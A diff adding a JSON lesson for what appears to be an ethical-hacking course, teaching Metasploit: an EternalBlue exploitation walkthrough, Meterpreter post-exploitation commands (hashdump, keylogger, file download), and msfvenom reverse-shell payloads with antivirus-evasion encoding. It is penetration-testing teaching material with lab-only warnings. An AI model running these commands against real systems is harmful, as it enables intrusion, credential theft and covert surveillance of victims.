@@ -1,0 +1,296 @@
+{
+  "title": "Exploitation with Metasploit Framework",
+  "image": "",
+  "key": "kaliLinuxMetasploit",
+  "order": 6,
+  "content": [
+    {
+      "type": "paragraph",
+      "text": "The Metasploit Framework is the world's most widely used penetration testing tool. It provides a comprehensive platform for developing, testing, and executing exploit code against remote targets. Metasploit is included in Kali Linux by default and is a must-know tool for every ethical hacker."
+    },
+    {
+      "type": "image",
+      "path": "introduction/144.png"
+    },
+    {
+      "type": "heading",
+      "text": "What is Metasploit?"
+    },
+    {
+      "type": "paragraph",
+      "text": "Metasploit Framework (MSF) is an open-source platform that simplifies the process of exploiting known vulnerabilities in systems. Originally developed by H.D. Moore in 2003, it was later acquired by Rapid7. It contains over 2,000 exploits, hundreds of payloads, and dozens of auxiliary modules for scanning, fuzzing, and more."
+    },
+    {
+      "type": "subheading",
+      "text": "Key Metasploit Components"
+    },
+    {
+      "type": "point",
+      "text": "Exploits: Code that takes advantage of a specific vulnerability in a target system."
+    },
+    {
+      "type": "point",
+      "text": "Payloads: Code that runs on the target after a successful exploit (e.g., reverse shell, Meterpreter)."
+    },
+    {
+      "type": "point",
+      "text": "Auxiliary Modules: Scanners, fuzzers, and other tools that do not exploit but support the attack."
+    },
+    {
+      "type": "point",
+      "text": "Encoders: Obfuscate payloads to evade antivirus detection."
+    },
+    {
+      "type": "point",
+      "text": "Post Modules: Executed after a successful compromise for privilege escalation and data extraction."
+    },
+    {
+      "type": "point",
+      "text": "Meterpreter: An advanced, dynamically extensible payload that runs entirely in memory."
+    },
+    {
+      "type": "heading",
+      "text": "Starting Metasploit"
+    },
+    {
+      "type": "subheading",
+      "text": "Initialize the Database"
+    },
+    {
+      "type": "paragraph",
+      "text": "Metasploit uses a PostgreSQL database to store scan results and workspace data. Initialize and start it before launching MSF:"
+    },
+    {
+      "type": "point",
+      "text": "sudo systemctl start postgresql — Start the PostgreSQL service."
+    },
+    {
+      "type": "point",
+      "text": "sudo msfdb init — Initialize the Metasploit database."
+    },
+    {
+      "type": "point",
+      "text": "msfconsole — Launch the Metasploit Framework console."
+    },
+    {
+      "type": "subheading",
+      "text": "Basic msfconsole Commands"
+    },
+    {
+      "type": "point",
+      "text": "help — Shows available commands."
+    },
+    {
+      "type": "point",
+      "text": "search ms17-010 — Search for exploits by name or CVE number."
+    },
+    {
+      "type": "point",
+      "text": "use exploit/windows/smb/ms17_010_eternalblue — Load a specific exploit module."
+    },
+    {
+      "type": "point",
+      "text": "info — Shows detailed information about the loaded module."
+    },
+    {
+      "type": "point",
+      "text": "show options — Displays all configurable options for the current module."
+    },
+    {
+      "type": "point",
+      "text": "set RHOSTS 192.168.1.1 — Set the target IP address."
+    },
+    {
+      "type": "point",
+      "text": "set LHOST 192.168.1.100 — Set your local IP (for reverse shells)."
+    },
+    {
+      "type": "point",
+      "text": "set LPORT 4444 — Set the port for the reverse connection."
+    },
+    {
+      "type": "point",
+      "text": "run or exploit — Execute the selected exploit."
+    },
+    {
+      "type": "point",
+      "text": "back — Return to the main msfconsole prompt."
+    },
+    {
+      "type": "point",
+      "text": "exit — Exit Metasploit."
+    },
+    {
+      "type": "image",
+      "path": "introduction/145.png"
+    },
+    {
+      "type": "heading",
+      "text": "Using Metasploit: Step-by-Step Example"
+    },
+    {
+      "type": "paragraph",
+      "text": "This example demonstrates exploiting EternalBlue (MS17-010) vulnerability on a Windows target (practice only on authorized test machines like Metasploitable or your own lab VMs)."
+    },
+    {
+      "type": "subheading",
+      "text": "Step 1: Scan for Vulnerability"
+    },
+    {
+      "type": "point",
+      "text": "use auxiliary/scanner/smb/smb_ms17_010"
+    },
+    {
+      "type": "point",
+      "text": "set RHOSTS 192.168.1.0/24"
+    },
+    {
+      "type": "point",
+      "text": "run   (Identifies vulnerable hosts)"
+    },
+    {
+      "type": "subheading",
+      "text": "Step 2: Load the Exploit"
+    },
+    {
+      "type": "point",
+      "text": "use exploit/windows/smb/ms17_010_eternalblue"
+    },
+    {
+      "type": "point",
+      "text": "set RHOSTS 192.168.1.5   (target IP found in step 1)"
+    },
+    {
+      "type": "subheading",
+      "text": "Step 3: Set the Payload"
+    },
+    {
+      "type": "point",
+      "text": "set payload windows/x64/meterpreter/reverse_tcp"
+    },
+    {
+      "type": "point",
+      "text": "set LHOST 192.168.1.100   (your Kali Linux IP)"
+    },
+    {
+      "type": "point",
+      "text": "set LPORT 4444"
+    },
+    {
+      "type": "subheading",
+      "text": "Step 4: Run the Exploit"
+    },
+    {
+      "type": "point",
+      "text": "exploit   (Launches the attack)"
+    },
+    {
+      "type": "point",
+      "text": "If successful, a Meterpreter session opens."
+    },
+    {
+      "type": "heading",
+      "text": "Meterpreter Commands"
+    },
+    {
+      "type": "paragraph",
+      "text": "Meterpreter is an advanced payload that gives you extensive control over the compromised system while remaining stealthy in memory."
+    },
+    {
+      "type": "point",
+      "text": "sysinfo — Shows system information of the target."
+    },
+    {
+      "type": "point",
+      "text": "getuid — Shows the current user on the target system."
+    },
+    {
+      "type": "point",
+      "text": "shell — Opens a command shell on the target."
+    },
+    {
+      "type": "point",
+      "text": "upload file.txt C:\\\\Users\\\\target\\\\ — Uploads a file to the target."
+    },
+    {
+      "type": "point",
+      "text": "download C:\\\\secret.txt — Downloads a file from the target."
+    },
+    {
+      "type": "point",
+      "text": "screenshot — Takes a screenshot of the target's desktop."
+    },
+    {
+      "type": "point",
+      "text": "keyscan_start — Starts a keylogger on the target."
+    },
+    {
+      "type": "point",
+      "text": "hashdump — Dumps the Windows password hashes."
+    },
+    {
+      "type": "point",
+      "text": "getsystem — Attempts to elevate privileges to SYSTEM level."
+    },
+    {
+      "type": "point",
+      "text": "run post/multi/recon/local_exploit_suggester — Suggests local privilege escalation exploits."
+    },
+    {
+      "type": "heading",
+      "text": "Creating Custom Payloads with msfvenom"
+    },
+    {
+      "type": "paragraph",
+      "text": "msfvenom is Metasploit's standalone payload generator and encoder. It creates custom malicious files for testing purposes."
+    },
+    {
+      "type": "point",
+      "text": "msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.100 LPORT=4444 -f exe -o payload.exe — Creates a Windows reverse shell executable."
+    },
+    {
+      "type": "point",
+      "text": "msfvenom -p android/meterpreter/reverse_tcp LHOST=192.168.1.100 LPORT=4444 -o app.apk — Creates an Android payload."
+    },
+    {
+      "type": "point",
+      "text": "msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=192.168.1.100 LPORT=4444 -f elf -o payload — Creates a Linux ELF payload."
+    },
+    {
+      "type": "point",
+      "text": "Use '-e x86/shikata_ga_nai -i 3' to encode the payload 3 times for AV evasion."
+    },
+    {
+      "type": "heading",
+      "text": "Metasploit Best Practices"
+    },
+    {
+      "type": "point",
+      "text": "Always work in a workspace: workspace -a mytest — Keeps results organized."
+    },
+    {
+      "type": "point",
+      "text": "Import Nmap results: db_import nmap_results.xml — Feed reconnaissance data into Metasploit."
+    },
+    {
+      "type": "point",
+      "text": "Use db_nmap within msfconsole to run Nmap and store results automatically."
+    },
+    {
+      "type": "point",
+      "text": "Always check 'show options' before running any module."
+    },
+    {
+      "type": "point",
+      "text": "Never use Metasploit on systems you do not own or lack explicit written permission to test."
+    },
+    {
+      "type": "heading",
+      "text": "Conclusion"
+    },
+    {
+      "type": "paragraph",
+      "text": "Metasploit is an indispensable tool in the ethical hacker's toolkit. Its modular design, vast exploit database, and powerful Meterpreter payload make it the gold standard for penetration testing. Mastering Metasploit requires practice — set up a safe lab environment using Metasploitable and Windows VMs to sharpen your skills legally and ethically."
+    }
+  ]
+}
